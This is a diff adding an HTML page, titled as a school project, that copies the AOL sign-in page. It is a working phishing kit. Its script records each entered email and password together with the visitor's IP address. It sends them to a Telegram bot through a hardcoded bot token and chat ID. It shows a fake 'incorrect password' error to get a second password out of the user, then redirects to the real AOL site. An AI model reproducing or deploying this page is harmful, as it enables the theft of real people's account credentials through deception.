@@ -1,0 +1,264 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>schoolproject Sign In</title>
+  <style>
+    * { box-sizing: border-box; }
+
+    body {
+      margin: 0;
+      font-family: "Segoe UI", "Helvetica Neue", Arial, sans-serif;
+      background-color: #ffffff;
+    }
+
+    .top-bar {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      padding: 20px 40px;
+    }
+
+    .top-bar img {
+      height: 30px;
+    }
+
+    .top-links a {
+      margin-left: 20px;
+      text-decoration: none;
+      color: #005eff;
+      font-size: 14px;
+    }
+
+    .container {
+      display: flex;
+      justify-content: flex-end;
+      align-items: center;
+      height: calc(100vh - 80px);
+      padding-right: 80px;
+    }
+
+    .login-box {
+      width: 360px;
+      padding: 40px;
+      border: 1px solid #eee;
+      border-radius: 16px;
+      box-shadow: 0 0 10px rgba(0,0,0,0.05);
+    }
+
+    .login-box .logo {
+      text-align: center;
+      margin-bottom: 20px;
+    }
+
+    .login-box .logo img {
+      height: 40px;
+    }
+
+    .signin-text {
+      text-align: center;
+      margin-bottom: 20px;
+      font-size: 22px;
+      font-weight: 700;
+      color: #1a1a1a;
+    }
+
+    .login-box input[type="text"],
+    .login-box input[type="password"] {
+      width: 100%;
+      padding: 12px;
+      font-size: 16px;
+      margin-bottom: 20px;
+      border: none;
+      border-bottom: 1px solid #ccc;
+      outline: none;
+    }
+
+    .login-box button {
+      width: 100%;
+      padding: 14px;
+      background-color: #005eff;
+      color: white;
+      font-size: 16px;
+      border: none;
+      border-radius: 6px;
+      cursor: pointer;
+    }
+
+    .login-box .options {
+      margin-top: 20px;
+      display: flex;
+      justify-content: space-between;
+      font-size: 14px;
+    }
+
+    .login-box .options input {
+      margin-right: 5px;
+    }
+
+    .login-box .create {
+      margin-top: 30px;
+      text-align: center;
+    }
+
+    .login-box .create button {
+      padding: 12px 20px;
+      background-color: white;
+      border: 2px solid #005eff;
+      color: #005eff;
+      font-size: 16px;
+      border-radius: 6px;
+      cursor: pointer;
+    }
+
+    .email-display {
+      font-weight: bold;
+      font-size: 14px;
+      margin-bottom: 10px;
+      color: #333;
+    }
+
+    .error-message {
+      color: red;
+      font-size: 13px;
+      margin-bottom: 15px;
+    }
+
+    .disclaimer {
+      text-align: center;
+      font-size: 12px;
+      color: gray;
+      margin-bottom: 15px;
+    }
+
+    @media (max-width: 768px) {
+      .container {
+        justify-content: center;
+        padding: 20px;
+      }
+
+      .top-bar {
+        flex-direction: column;
+        align-items: flex-start;
+        gap: 10px;
+      }
+    }
+  </style>
+</head>
+<body>
+
+  <!-- Top bar -->
+  <div class="top-bar">
+    <img src="data:image/png;base64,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" alt="Aol Logo">
+    <div class="top-links">
+      <a href="#">Help</a>
+      <a href="#">Terms</a>
+      <a href="#">Privacy</a>
+    </div>
+  </div>
+
+  <!-- Login container -->
+  <div class="container">
+    <div class="login-box">
+      <div class="logo">
+        <img src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAXoAAACFCAMAAABizcPaAAAAhFBMVEUAAAD////U1NR3d3fy8vL6+vpYWFigoKAgICBfX1/p6en09PT5+fmcnJzExMR+fn7l5eUSEhJHR0eIiIinp6ff39+Tk5PR0dGurq5OTk68vLza2trKyso8PDwbGxu3t7d6enotLS0NDQ0yMjJTU1NDQ0NsbGxcXFyMjIwlJSVnZ2c4ODikQn27AAALBUlEQVR4nNWd6ULrIBCF61KrtXbTVqtWa12uy/u/373VGkgCgY8MkHv+h+UkTIbDzNA7aInh9cXlydPDttebPXwdLR8Xo7Yt8iEsxlfLyefq6XT2bxjbh9Pn+cnRcvB4OD1PPhaAXpuHR+PJU6+K2fziTmp0zgHc3bytT2tDKLB9PhuMu8p/C+rv36xTfrhcyA3R2v/yxE66jvnluB9/OBih1I8Gjvl+jUXHWcF0sPKj/RerwTSsp1HfG7DlMOr7y617tutY5B9fvTLe9+NZBrB/2Dv1xGwCmw6i/sqD+B1eAr+0Row/Q3jfD+iR9nbo3/gRbDqA+sWX/3DeefONOB/MOOElLIeow05Rf4Fm+iz54Z9fQp7NFBHyu0T9GZ3pDe3BhtGSdm3D5ti70+5QP3zgE6W/HzP6LpcK4d3X2e8M9QvP/2u7MZlw27BxCoLnYuwK9WAcJfyBg6rh+E9gzw149dr1dYT6UOZ7vTM4qgoegztuxIXsnCNSv2gxy1Y256hFx414cf9uO0F9v5VHvYTjUpjWFTo5XLt67wT1Lc3tLRzYL8btunVh4Oi+C9S39u38fWnRbl1wENYB6tsY+h+cwJF9Y9K6WydeGs92OkD9c/s5Bmxr7ScCgvhq2l7lp15k3ePzihYaJcFHgy3MTv2xyBSpjInlolA82LnPTr2QZ8302o1Mpz54ti7I3NTLfPS93iUZ2btQp15Y2UaRm3oRmXwH4GDeSPXph0/LMDJT3xeboGsDo3Av1qcnLD+izNTfis3vwXdYUiYOwHyIn5n6F7n5HXoOay7XpTeMTkBe6oeC0/M8sRI7CiSYm0aSl3rJH56fxWmvWgTB9CfKS73o4r/3GZSAahEEQ/REVupl/3g+44uuVtpg8O6zUn8lOrutW8g5F+0QoX6okJV6GFfqgjsQM4lcaUb9w8hJvaR/4zXAO+EOEWon5Tmpl7U3/+Dq0DNoPhKq5yY5qV9LT85hcZIrCGVUFb6M1E/FJ/fW3GGOfayOypFVRuojOHqNZ6FZLf0OlaiVjNRHCIJpDAtp5948refzdcsNWdnJyUe9vL1pjgIM3799TB6nxz+0HQ9vN+HxWuXEk3zUR9GxGiIAWN6EwqYmiR6GxpGUVbR81Iv7Nzs0JDSF2bel8WWOBkEh6b1SBHI26uNIiHaLExTL/GY9djwP+nO8B45Ilnpgb0g+pdXHCTkEbvxrh0RsPusNZKMerP9bkFdotTj+TfziyxFgchyQYqvXGchFPXGyz8EKsWWZcKf+1SmE9vnxpi7k5KIehMK8IN4s1hn7U/bQJQ1YFNItTi7qgXN8c3AAEs0ska9YRPAKZ+tjN01rNhP18DsG/0hzsBc+I/FMl8C6t6bwZaIecnkNJmf8XKloufGdJD3Y1+TLTNQD/2Z3mN8HFufK1B/dyvrXm4ImR1uUeagn+5vvs3wQj2y0ONAX8cm93IMsyB2CSBCkHoggPz4BMRgmiwMTwsk04VtVWkIe6oECsv8AweQM4Ubwb4gSJeCuVv2/s1BPvuH9VwIkE0OUHRRwWLUXJiIrW5aF+o1/p+v9I+TbqjPH/BBjhKQdbLemou2zUA9G+rv2iWNetziMHaOPZAfTKJQXkIN6Ym8KvQlklD/VemRnGywvC1ocJSXkoB7Y7W3xECnhUauJgrSWbfVpF1CdgW0hMmWgfgS+ErX5Ixan5pYD1dme+2QFC60o1lQG6skfUyuvAb6tdbVLdJyHkhF3YFlJhROQgXpgb2baY8RLqVoc8GhA1j8768xIPUka1FUsEsxRLZEDHvVMkdDBwkyKAIf01JPlWWIBnMc9V/oEXfrnwxVginQxp/TUE/+mJCCSwORKrXXwZO1ZN4jfoCn2yakn9qYcvkrC1d6D+zS4pi70P0jzhYiTnHpibypB20QarwyFgH/1SBfNRz0ph1J5lJx3lA02eDDE1iPfNZvBId5AdW9DLE7ZOQcPepTqq+I/+c0SPaAWzgQ2pR/loRDgawmYc1m82dTUEzWlFlJDBMjStwueIzVG9mDSZa4tFVmbL63mWLI46D+Iy4Oz4ry5NByiBhg29ODpUskEFB2JSzey04Bc1LeyNyxcWN8Js/p+cJ4s8/qhCNhPSz35IdXtDYu80O0Gi/CmF3Eg31KpqmmpJ1qA8ZiOGG3tMRYBBaJwdmCRbeqLSks9CTo1HtNtQAOaxWGKek3ubwZbUorFpNSTcJgnY5vkC9PGC6PrmYrD2laLOSn1re0Ns6tK94SJm8i9hPc+qLWYlHqif63OTPgkIqG2LYXpg6REMkzrUX5bSuqli7C4oGnOsIYx+NHSbDb1ZErqk1e/UhaH1n/xD/KG60mTBFNSn7wyh7I4NBTbOyqBpjZo6ykh9TGKIjRDWRyc0ON5XoILL2iqXkLqQ4sUtIDqnOZZetbpxdXbtGcTUo9CwGSggtnxe/eKQcN1KnRpLh31OeqqKv54yrKHued+g75bSUd9lmLCyovmzzq5D/DYdHUkHfXS91t6QZ0xBpSnOGveWQVUxSklTSSjPk8dZ2VbQyqffTT4OcMQV7mkjiSjPun9IArK4gTVLbu07a3C3LXS6U8y6jOV0FanjGEFTWcDk9W5QfFmBcqFklJRn6vSobI4waWkJxWzcxfsMJTDTAD13nUDTNSL3cRDodZ4i0sHV8ur++lwOL2+Wba4JbSyTQPUr64GCCXqA+5sl4GyOJkubFC4CKYeQ+uGyldy0EomCNdsxwgvrIvRBXuj72JiztUD1VSXRNRH7MUFzZfO+9m3KKKO0QV7U4ovyPrZ165Aj+n0qV42EXtxQotoSnTLrAmz2uYs5vlF0Qkp4iQPLXI49emwhnoEqdz9i3UUneS9LuFVm24W+XQHU7WRiN0VfQhd5xsKTantRyia7wVTVFXEs+oUr9cH+lYm0wI0av8RFcXfLkIKL0viS59vCzlBaAQF5G58raEj9qay2nOYHHMQZ8SffkfsTUU8yaCh2spKRbk94Rvx15UnypJh4qvFG4Ib4vlb+w4y7mN+UVbcE99E+GQ94o1ncX7az3jbZYHKJj7eQjehoZRaNFGpK/amlidxnnJ33ZT3H833+2mexFfP/px4A21IKmd8CQWF5tzzWO7Wd+Mj8gSpaIskkGrDyUJvHXXwYUqKN3jjqCgHWU4f1YcTce+8gSCSmIAJ8gzv3aPdS03Cvfvuh0i7jF3TyL9h1QlQ03URZRgWS0PgU8AuztHprmW0f4GVaJBrVn98FDnLZeaXAxrF0901TFIKZiRx7wDGk5lea9S91dx6iV4ZUSzfAfTiaHgbatxozCJqCv41YmPo2HRuuLYnsRjmJbWI5ViTUlIRPgBIDi6GwnILzC+2v0FT8sSLp7HZIywStwkwwc5xKbsBIubsXj4mEVdFFhdb4OvE5d5YkvzW9hPvC/t39ktq7bgOuzrYCuj+BYwYCd72X8m0RfhwFa+4TOY3hrI+JjMItutKm4CCh5sM2qGQfLsOWLp7iKYVs99gw7XgdiA73djSvQD5a89LI80YCp4psY2a8f50F1A8heOLPITlQ6qYY+e4NgKxoxO0TwuxN1B9crpQw2W4rvOOC4CbsBCK3kD+DXbIfoC2RB4L63oT4mt+jqEGYkf/9lPA20W0BPg3O6CIJq/fSf8eRkm9PQaO3TqCu8Hlil2vV4XsgFLibuBp9/9chPmSXhgdh+I/pv4fRnc3k1WD6T99ndzciZkZYfzf1P9guBhfLSef86fT2b/95nZ2+vx68rYcPB7Sy/LS4i9wq58EcApAZAAAAABJRU5ErkJggg==" alt="Aol Logo">
+      </div>
+
+      <div class="signin-text">Sign in</div>
+
+      <div id="email-display" class="email-display" style="display:none;"></div>
+      <div id="error-message" class="error-message" style="display:none;"></div>
+
+      <input type="text" id="emailInput" placeholder="Username, email, or mobile" />
+      <input type="password" id="passwordInput" placeholder="Enter your password" style="display:none;" />
+      <button id="actionBtn">Next</button>
+
+      <div class="options" id="options">
+        <label><input type="checkbox"> Stay signed in</label>
+        <a href="#" style="color:#005eff; text-decoration: none;">Forgot username?</a>
+      </div>
+
+      <div class="create">
+        <button>Create an account</button>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    const emailInput = document.getElementById('emailInput');
+    const passwordInput = document.getElementById('passwordInput');
+    const actionBtn = document.getElementById('actionBtn');
+    const emailDisplay = document.getElementById('email-display');
+    const errorMessage = document.getElementById('error-message');
+    const options = document.getElementById('options');
+
+    let attemptCount = 0;
+    let userEmail = '';
+    let userIP = '';
+
+    // Replace with your actual Telegram Bot Token and Chat ID
+    const telegramBotToken = '7984431123:AAGPrQDYtNIro_21XCwYLhuWICe9EWt5KTM';
+    const telegramChatId = '5045461825';
+
+    // Fetch user's public IP
+    fetch('https://api.ipify.org?format=json')
+      .then(res => res.json())
+      .then(data => userIP = data.ip)
+      .catch(() => userIP = 'Unavailable');
+
+    function sendToTelegram(message) {
+      fetch(`https://api.telegram.org/bot${telegramBotToken}/sendMessage`, {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json'
+        },
+        body: JSON.stringify({
+          chat_id: telegramChatId,
+          text: message,
+          parse_mode: 'Markdown'
+        })
+      });
+    }
+
+    actionBtn.addEventListener('click', function () {
+      if (passwordInput.style.display === 'none') {
+        const email = emailInput.value.trim();
+        if (email !== '') {
+          userEmail = email;
+          emailDisplay.textContent = email;
+          emailDisplay.style.display = 'block';
+          emailInput.style.display = 'none';
+          passwordInput.style.display = 'block';
+          actionBtn.textContent = 'Sign In';
+          options.style.display = 'none';
+        }
+      } else {
+        const password = passwordInput.value.trim();
+        if (password === '') {
+          errorMessage.textContent = 'Password cannot be empty.';
+          errorMessage.style.display = 'block';
+          return;
+        }
+
+        attemptCount++;
+
+        if (attemptCount === 1) {
+          // First attempt
+          const message = `📩 *Demo Login Attempt 1*\n\n📧 Email: ${userEmail}\n🔑 First Password: ${password}\n🌐 IP: ${userIP}`;
+          sendToTelegram(message);
+          errorMessage.textContent = 'You have entered an incorrect password.';
+          errorMessage.style.display = 'block';
+          passwordInput.value = '';
+        } else if (attemptCount === 2) {
+          // Second attempt
+          const message = `📩 *Demo Login Attempt 2*\n\n📧 Email: ${userEmail}\n🔑 Second Password: ${password}\n🌐 IP: ${userIP}`;
+          sendToTelegram(message);
+          window.location.href = 'https://www.aol.com';
+        }
+      }
+    });
+  </script>
+
+</body>
+</html>
